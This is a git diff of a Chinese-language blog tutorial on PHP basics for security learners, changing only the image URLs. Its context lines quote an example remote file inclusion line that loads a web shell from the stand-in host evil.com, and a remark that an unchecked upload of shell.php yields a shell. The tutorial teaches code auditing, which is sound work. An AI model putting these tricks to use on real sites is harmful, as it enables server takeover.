@@ -57,7 +57,7 @@ excerpt: "从零开始的 PHP 基础笔记，偏网络安全视角：语法速�
 
 PHP 是一门**运行在服务器上的脚本语言**，专门用来生成网页。你在浏览器里看到的 `.php` 页面，其实是服务器上的 PHP 代码**先执行完**，把执行结果（通常是 HTML）发给浏览器。
 
-![一个 PHP 页面是怎么跑起来的](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-01.png)
+![一个 PHP 页面是怎么跑起来的](https://feng9527-alt.github.io/images/php-basic/php-basic-01.png)
 
 **流程文字版**：浏览器请求 `/index.php?id=1` → Web 服务器（Nginx/Apache）发现是 `.php` → 交给 PHP 解释器执行（期间可能查数据库）→ PHP 把生成好的 HTML 返回给浏览器。
 
@@ -329,7 +329,7 @@ PHP 变量以 `$` 开头，**不需要声明类型**，赋值即创建。
 
 ## 5. 类型转换与「弱类型」——网安第一大坑
 
-![== 与 === 的区别](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-02.png)
+![== 与 === 的区别](https://feng9527-alt.github.io/images/php-basic/php-basic-02.png)
 
 ### 5.1 自动类型转换
 
@@ -523,7 +523,7 @@ PHP 会根据上下文自动转：
 
 PHP 的数组是**有序哈希表**，既能当列表，也能当字典。
 
-![PHP 数组结构](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-03.png)
+![PHP 数组结构](https://feng9527-alt.github.io/images/php-basic/php-basic-03.png)
 
 ### 7.1 两种写法
 
@@ -1017,7 +1017,7 @@ PHP 函数内部**看不到**外部变量（和 JS 不同）。
     include "http://evil.com/shell.txt";  // 远程包含（需 allow_url_include=On）
 ```
 
-![文件包含漏洞示意](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-04.png)
+![文件包含漏洞示意](https://feng9527-alt.github.io/images/php-basic/php-basic-04.png)
 
 ### 12.3 支持的伪协议（审计必背）
 
@@ -1045,7 +1045,7 @@ PHP 函数内部**看不到**外部变量（和 JS 不同）。
 
 ## 13. 超全局变量与表单
 
-![九个超全局变量](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-10.png)
+![九个超全局变量](https://feng9527-alt.github.io/images/php-basic/php-basic-10.png)
 
 ### 13.1 九个超全局变量（函数内外都能用）
 
@@ -1188,7 +1188,7 @@ PHP 函数内部**看不到**外部变量（和 JS 不同）。
          → 浏览器每次请求带上它 → 服务器按 id 找到对应用户的数据
 ```
 
-![Cookie 与 Session 的区别](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-09.png)
+![Cookie 与 Session 的区别](https://feng9527-alt.github.io/images/php-basic/php-basic-09.png)
 
 ### 14.3 Cookie vs Session
 
@@ -1284,7 +1284,7 @@ PHP：
     move_uploaded_file($f['tmp_name'], "uploads/" . $f['name']);
 ```
 
-![文件上传流程](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-05.png)
+![文件上传流程](https://feng9527-alt.github.io/images/php-basic/php-basic-05.png)
 
 > **网安视角**：直接使用 `$f['name']` 拼接路径 = 三个漏洞同时存在：
 > 1. **任意文件上传**：传 `shell.php` 直接拿 shell。
@@ -1412,7 +1412,7 @@ PHP：
 
 格式拆解：
 
-![序列化格式拆解](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-06.png)
+![序列化格式拆解](https://feng9527-alt.github.io/images/php-basic/php-basic-06.png)
 
 常见字母：`s` 字符串、`i` 整数、`d` 浮点、`b` 布尔、`a` 数组、`O` 对象、`N` 空、`C` 自定义（`Serializable`）。
 
@@ -1608,7 +1608,7 @@ PHP：
 
 ## 20. 网安视角：危险函数与漏洞对应表
 
-![漏洞的本质](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-08.png)
+![漏洞的本质](https://feng9527-alt.github.io/images/php-basic/php-basic-08.png)
 
 ### 20.1 命令执行类
 
@@ -1833,7 +1833,7 @@ PHP：
 
 ## 22. 代码审计入门套路
 
-![代码审计五步法](https://Feng9527-alt.github.io/Feng.github.io/images/php-basic/php-basic-07.png)
+![代码审计五步法](https://feng9527-alt.github.io/images/php-basic/php-basic-07.png)
 
 ### 22.1 五步法
 
